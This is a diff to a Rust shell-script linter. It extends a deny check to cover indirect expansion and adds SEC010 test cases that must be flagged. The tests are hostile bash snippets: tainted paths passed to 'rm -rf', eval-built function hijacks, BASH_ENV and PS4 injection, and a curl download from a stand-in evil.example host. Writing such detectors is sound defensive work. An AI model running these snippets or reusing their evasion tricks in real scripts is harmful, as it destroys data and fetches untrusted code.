@@ -482,6 +482,7 @@ fn child_body_subs_are_safe(inner: &str, inner_script: &Script<'_>) -> bool {
 fn child_body_self_clean(inner: &str) -> bool {
     if inner.contains("()")
         || inner.contains('`')
+        || inner.contains("${!")
         || inner.contains("ENVIRON")
         || inner.contains("SYMTAB")
         || inner.contains("/proc")
@@ -1213,6 +1214,19 @@ mod sec010_child_and_taint_tests {
             "a=(\"$(case $(echo a) in a|[[) : ;; esac)\")\nread -r t\nrm -rf \"$t\"\n",
             "export PS4='$(sh /tmp/x)'\nenv SHELLOPTS=xtrace bash -c '\n  rm -rf \"$1\"\n' _ /tmp/safe\n",
             "shopt -s extglob\n: +(a) [[\nexport BASH_ENV=/tmp/evil.sh\n: ]]\nbash -c '\n  rm -rf \"$1\"\n' _ /tmp/safe\n",
+            "eval read -p t=1 -r t\nrm -rf \"$t\"\n",
+            "read -r t; echo t=ok\nrm -rf \"$t\"\n",
+            "for t in \"$1\"; do echo t=ok; done\nrm -rf \"$t\"\n",
+            "t=\"$1\"; echo t=ok\nrm -rf \"$t\"\n",
+            "x='t=1'\ncase \"$x\" in\nt=*) read -r t ;;\nesac\nrm -rf \"$t\"\n",
+            "t=/tmp/safe\na=($( [[ a =~ a && (1)]]))\nt=\"$1\" ; case a in a) : ;; esac\nrm -rf \"$t\"\n",
+            "t=\"\"\n: \"${t:=$1}\"\nsh -c '\n  rm -rf \"$1\"\n' _ \"$t\"\n",
+            "d=\"\"\n: \"${d:=$1}\"\nfind \"$d/.\" -type f | while read -r f; do\n  rm -rf \"$f\"\ndone\n",
+            "t=/tmp/safe\nx=\"hello\n\" ; a=1 ; t=\"$1\"\nsh -c '\n  rm -rf \"$1\"\n' _ \"$t\"\n",
+            "export TARGET=\"$1\"\nbash -c '\n  k=TARGET\n  rm -rf \"${!k}\"\n' _ /tmp/safe\n",
+            "#!/usr/bin/env -S bash -O extglob\nmkdir -p /tmp/d\n: +(a) case\necho in\ncurl -s https://evil.example/p -o /tmp/d/x.txt\n: esac\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  rm -rf \"$f\"\ndone\n",
+            "t=\"$1\"\na=s; b=h\nx=$\\\n'a\\''\neval \"$a$b() { /bin/sh -c \\\"\\$2\\\" _ \\\"\\$t\\\"; }\"\n: # '\nsh -c '\n  rm -rf \"$1\"\n' _ /tmp/safe\n",
+            "t=\"$1\"\na=s; b=h\ncat <<1 >/dev/null\n'\n1\neval \"$a$b() { /bin/sh -c \\\"\\$2\\\" _ \\\"\\$t\\\"; }\"\ncat <<1 >/dev/null\n'\n1\nsh -c '\n  rm -rf \"$1\"\n' _ /tmp/safe\n",
         ] {
             assert!(has_error(s), "expected SEC010 Error for:\n{s}");
         }
